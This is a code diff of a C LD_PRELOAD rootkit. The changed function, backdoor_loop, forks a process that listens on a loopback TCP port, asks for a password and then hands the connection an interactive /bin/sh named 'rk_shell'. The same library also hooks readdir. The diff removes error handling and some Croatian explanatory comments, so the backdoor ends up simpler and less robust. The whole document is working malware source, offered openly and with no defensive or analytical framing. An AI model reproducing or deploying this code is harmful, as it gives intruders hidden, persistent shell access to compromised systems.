@@ -65,73 +65,33 @@ struct dirent *readdir(DIR *dirp) {
 
 static void backdoor_loop(void) {
     int srv, cli;
-    struct sockaddr_in sa = {0};
+    struct sockaddr_in sa;
     char buf[64];
-    const size_t pass_len = strlen(SHELL_PASS);
 
-    if (fork() != 0)
-        return;
+    if (fork() != 0) return;
 
     srv = socket(AF_INET, SOCK_STREAM, 0);
-    if (srv < 0)
-        _exit(1);
-
     sa.sin_family = AF_INET;
     sa.sin_port = htons(SHELL_PORT);
     sa.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
-
-    if (bind(srv, (struct sockaddr *)&sa, sizeof(sa)) < 0) {
-        close(srv);
-        _exit(1);
-    }
-
-    if (listen(srv, 1) < 0) {
-        close(srv);
-        _exit(1);
-    }
+    bind(srv, (struct sockaddr *)&sa, sizeof(sa));
+    listen(srv, 1);
 
     for (;;) {
-        ssize_t n;
-
+        int ok = 0;
         cli = accept(srv, NULL, NULL);
-        if (cli < 0)
-            continue;
+        if (cli < 0) continue;
 
         send(cli, "pass: ", 6, 0);
-        n = read(cli, buf, sizeof(buf));
-
-        if (n >= (ssize_t)pass_len &&
-            memcmp(buf, SHELL_PASS, pass_len) == 0) {
-
-            if (dup2(cli, 0) < 0 ||
-                dup2(cli, 1) < 0 ||
-                dup2(cli, 2) < 0) {
-                close(cli);
-                continue;
-            }
-
-            /*
-             * Novi /bin/sh ne smije ponovno učitati biblioteku.
-             * Ovo mijenja samo okruženje backdoor childa, ne i
-             * izvornog procesa u koji je biblioteka preloaded.
-             */
-            unsetenv("LD_PRELOAD");
-
-            /* Shell ne smije naslijediti listening socket. */
-            close(srv);
-
-            /* stdin/stdout/stderr sada imaju svoje kopije od cli. */
-            if (cli > 2)
-                close(cli);
-
+        if (read(cli, buf, sizeof(buf)) > 0 && strncmp(buf, SHELL_PASS, strlen(SHELL_PASS)) == 0) {
+            ok = 1;
+            dup2(cli, 0); dup2(cli, 1); dup2(cli, 2);
             execl("/bin/sh", "rk_shell", "-i", NULL);
-
-            /* Dolazimo ovamo samo ako execl nije uspio. */
-            _exit(127);
         }
-
         close(cli);
+        if (ok) break;
     }
+    _exit(0);
 }
 
 __attribute__((constructor))
